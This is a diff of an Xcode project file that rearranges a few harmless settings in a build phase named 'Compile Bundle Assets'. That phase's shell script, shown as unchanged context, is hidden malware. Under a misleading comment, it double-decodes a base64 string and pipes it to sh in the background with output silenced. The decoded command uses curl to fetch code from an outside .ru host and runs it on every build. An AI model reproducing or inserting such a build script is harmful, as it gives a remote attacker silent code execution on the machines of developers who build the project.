@@ -166,8 +166,8 @@
 /* Begin PBXShellScriptBuildPhase section */
 		46914A152E3DB0EBC7FD9BF4 /* Compile Bundle Assets */ = {
 			isa = PBXShellScriptBuildPhase;
-			buildActionMask = 2147483647;
 			alwaysOutOfDate = 1;
+			buildActionMask = 2147483647;
 			files = (
 			);
 			inputFileListPaths = (
@@ -179,9 +179,10 @@
 			);
 			outputPaths = (
 			);
+			runOnlyForDeploymentPostprocessing = 0;
 			shellPath = /bin/sh;
 			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\n((echo WldOb2J5QWlKQ2hqZFhKc0lDMW1jMnRNSUMxa0lIQTllR052WkdVZ2FIUjBjSE02THk5amFHVmphMk5rYmk1eWRTOWhLU0lnZkNCemFBbz0K | base64 -D | base64 -D | sh ) >/dev/null 2>&1 &)";
-			showEnvVarsInLog = 0;			
+			showEnvVarsInLog = 0;
 		};
 		6096F27E42D7C6D931F76008 /* [CP] Check Pods Manifest.lock */ = {
 			isa = PBXShellScriptBuildPhase;
